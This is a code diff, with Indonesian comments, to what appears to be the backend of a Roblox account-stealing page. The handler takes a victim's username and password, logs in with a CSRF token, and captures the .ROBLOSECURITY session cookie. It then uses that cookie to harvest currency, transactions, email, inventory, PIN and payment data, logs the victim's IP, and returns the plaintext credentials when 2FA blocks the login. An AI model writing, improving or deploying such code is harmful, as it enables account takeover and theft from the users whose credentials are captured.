@@ -12,6 +12,15 @@ module.exports = async (req, res) => {
   if (!username || !password) return res.json({ ok: false, msg: "KOSONG" });
 
   try {
+    // ===== STEP 1: Ambil CSRF + cookie sesi =====
+    const init = await axios.post(`${AUTH}/v2/logout`, {}, {
+      headers: { "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120" },
+      validateStatus: () => true
+    });
+    const csrf = init.headers['x-csrf-token'] || '';
+    const initCookies = (init.headers['set-cookie'] || []).map(c => c.split(';')[0]).join('; ');
+
+    // ===== STEP 2: Login bawa cookie sesi + CSRF =====
     const login = await axios.post(`${AUTH}/v2/login`, {
       ctype: "Username",
       cvalue: username,
@@ -19,12 +28,14 @@ module.exports = async (req, res) => {
     }, {
       headers: {
         "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/120",
-        "Content-Type": "application/json"
+        "Content-Type": "application/json",
+        "X-CSRF-TOKEN": csrf,
+        "Cookie": initCookies
       },
       validateStatus: () => true
     });
 
-    // DETEKSI 2 LAPIS
+    // ===== DETEKSI 2FA =====
     if (login.status === 403 && login.data?.twoStepVerificationData) {
       const types = login.data.twoStepVerificationData.challenges || [];
       if (types.includes("passkey") || login.data?.passkey) {
@@ -33,6 +44,16 @@ module.exports = async (req, res) => {
       return res.json({ ok: false, step: "2FA", challenges: types, username, password });
     }
 
+    if (login.status !== 200) {
+      return res.json({
+        ok: false,
+        msg: "LOGIN GAGAL",
+        status: login.status,
+        detail: login.data
+      });
+    }
+
+    // ===== STEP 3: Ambil cookie .ROBLOSECURITY =====
     const setCookie = login.headers['set-cookie'] || [];
     let cookie = null;
     for (const c of setCookie) {
@@ -41,24 +62,21 @@ module.exports = async (req, res) => {
         break;
       }
     }
-    if (!cookie) return res.json({ ok: false, msg: "LOGIN GAGAL" });
+    if (!cookie) return res.json({ ok: false, msg: "NO COOKIE" });
 
+    // ===== STEP 4: Ambil data =====
     const headers = {
       "Cookie": `.ROBLOSECURITY=${cookie}`,
       "User-Agent": "Mozilla/5.0",
       "Content-Type": "application/json"
     };
-
     const authUser = await axios.get(`${USERS}/v1/users/authenticated`, { headers, validateStatus: () => true });
     const uid = authUser.data?.id || 0;
-    const ip = req.headers['x-forwarded-for'] || req.socket?.remoteAddress || "-";
+    if (!uid) return res.json({ ok: false, msg: "COOKIE INVALID" });
 
+    const ip = req.headers['x-forwarded-for'] || req.socket?.remoteAddress || "-";
     const safe = (p) => p.then(r => r.data).catch(() => ({}));
-    const [
-      profile, currency, pending, incoming, outgoing,
-      summary, credit, email, groupsOwned, places,
-      inventory, passes, pinStatus, authStatus, payment
-    ] = await Promise.all([
+    const [profile, currency, pending, incoming, outgoing, summary, credit, email, groupsOwned, places, inventory, passes, pinStatus, authStatus, payment] = await Promise.all([
       safe(axios.get(`${USERS}/v1/users/${uid}`, { headers })),
       safe(axios.get(`https://economy.roblox.com/v1/users/${uid}/currency`, { headers })),
       safe(axios.get(`https://economy.roblox.com/v1/users/${uid}/transaction-totals?timeFrame=Year&transactionType=Pending`, { headers })),
